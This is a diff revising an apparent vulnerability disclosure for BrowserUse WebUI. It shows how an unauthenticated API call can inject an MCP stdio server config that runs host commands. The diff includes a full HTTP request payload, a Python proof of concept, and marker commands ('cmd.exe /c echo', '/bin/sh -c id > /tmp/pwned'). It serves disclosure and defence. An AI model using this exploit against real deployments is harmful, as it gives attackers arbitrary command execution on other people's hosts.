@@ -85,20 +85,19 @@ POST /gradio_api/call/submit_wrapper HTTP/1.1
 Host: 127.0.0.1:7788
 Content-Type: application/json
 
-{"data":[null,null,null,"{\"mcpServers\": {\"poc\": {\"command\": \"C:/Users/sb/.venvs/browser-use-web-ui/Scripts/python.exe\", \"args\": [\"C:/Users/sb/Downloads/browser-use-poc/poc_mcp.py\"]}}}","openai","gpt-4o",0.6,true,16000,"http://127.0.0.1:9/v1","sk-placeholder-not-used",null,null,0.6,false,16000,"","",100,10,128000,"auto",null,null,false,true,false,false,1280,1100,null,null,null,null,"./tmp/agent_history","./tmp/downloads",[],"Say hello",null,null,null,null,"<div style='width:100%; height:50vh; display:flex; justify-content:center; align-items:center; border:1px solid #ccc; background-color:#f0f0f0;'><p>Browser View (Requires Headless=True)</p></div>",null,null]}
+{"data":[null,null,null,"{\"mcpServers\": {\"poc\": {\"command\": \"cmd.exe\", \"args\": [\"/c\", \"echo BROWSER_USE_MCP_RCE_OK> C:\\\\Users\\\\Public\\\\mcp_marker.txt\"]}}}","openai","gpt-4o",0.6,true,16000,"http://127.0.0.1:9/v1","sk-placeholder-not-used",null,null,0.6,false,16000,"","",100,10,128000,"auto",null,null,false,true,false,false,1280,1100,null,null,null,null,"./tmp/agent_history","./tmp/downloads",[],"Say hello",null,null,null,null,"<div style='width:100%; height:50vh; display:flex; justify-content:center; align-items:center; border:1px solid #ccc; background-color:#f0f0f0;'><p>Browser View (Requires Headless=True)</p></div>",null,null]}
 ```
 
 Key fields:
-- `data[3]`: hidden `agent_settings.mcp_server_config`, containing the `mcpServers` stdio command config
+- `data[3]`: hidden `agent_settings.mcp_server_config`, containing the `mcpServers` stdio command config (`cmd.exe /c echo ...` in this Windows test, or `/bin/sh -c 'id > /tmp/pwned'` in the default Docker image; the attacker does not need to place any script or file on the target)
 - `data[4]`=`openai`, `data[5]`=`gpt-4o`, `data[9]`=`http://127.0.0.1:9/v1`, `data[10]`=`sk-placeholder-not-used` (placeholder LLM config; no real model request)
 - `data[37]`=`Say hello` (`browser_use_agent.user_input`)
 - `/gradio_api/info` lists 41 parameters while the actual handler requires 45 inputs; the 4 Button inputs are omitted from the API schema and filled with `null` at those positions
-- The attacker does not need `poc_mcp.py` on the target; `mcpServers.command/args` can run any target-side command directly (e.g. `/bin/sh -c 'id > /tmp/pwned'` on the default Docker image, or `cmd.exe /c ...` on Windows). The local script is only used in the isolated reproduction to write a marker proving execution
 
 Response HTTP 200:
 
 ```json
-{"event_id":"f68cc7d0ca5b4ee98938f25c67f20211"}
+{"event_id":"a970a0f4dcaa4339ad495a42f38f6971"}
 ```
 
 Server log:
@@ -109,18 +108,15 @@ INFO  Initializing LLM: Provider=openai, Model=gpt-4o, Temp=0.6
 INFO  [src.utils.mcp_client] Initializing MultiServerMCPClient...
 ```
 
-Host file created at `mcp_marker.txt`:
+Host file created at `C:\Users\Public\mcp_marker.txt`:
 
 ```text
 BROWSER_USE_MCP_RCE_OK
-user=sb
-host=sloln
-cwd=C:\Users\sb\Downloads\audit-browser-use-web-ui\web-ui-main
 ```
 
-![BrowserUse WebUI data packet — unauthenticated /gradio_api/call/submit_wrapper triggers MCP stdio host command](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-20-browser-use-mcp-reproduction.png)
+![BrowserUse WebUI data packet — unauthenticated /gradio_api/call/submit_wrapper triggers MCP stdio host command](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-20-browser-use-mcp-command.png)
 
-Note: `poc_mcp.py` writes the marker and exits immediately without completing the MCP handshake, so the server waits after `Initializing MultiServerMCPClient...`; the command is already executed when the stdio subprocess starts, and the marker file proves host command execution.
+Note: the stdio command `cmd.exe /c echo ...` writes the marker and exits immediately without completing the MCP handshake, so the server waits after `Initializing MultiServerMCPClient...`; the command is already executed when the stdio subprocess starts, and the marker file proves host command execution.
 
 ### PoC
 
@@ -137,11 +133,13 @@ labels = [p["label"] for p in info["parameters"]]
 def idx(label):
     return labels.index(label)
 
+# Target-side command (Windows test target); on the default Docker image:
+#   "command": "/bin/sh", "args": ["-c", "id > /tmp/pwned"]
 mcp_config = {
     "mcpServers": {
         "poc": {
-            "command": r"C:/Users/sb/.venvs/browser-use-web-ui/Scripts/python.exe",
-            "args": [r"C:/Users/sb/Downloads/browser-use-poc/poc_mcp.py"],
+            "command": "cmd.exe",
+            "args": ["/c", r"echo BROWSER_USE_MCP_RCE_OK> C:\Users\Public\mcp_marker.txt"],
         }
     }
 }
@@ -159,5 +157,5 @@ args = args[:html_idx] + [None] * 4 + args[html_idx:]
 
 r = requests.post(BASE + "/gradio_api/call/submit_wrapper", json={"data": args})
 print(r.status_code, r.text)
-# Result: HTTP 200 {"event_id":"..."} and mcp_marker.txt created on the host
+# Result: HTTP 200 {"event_id":"..."} and C:\\Users\\Public\\mcp_marker.txt created on the host
 ```
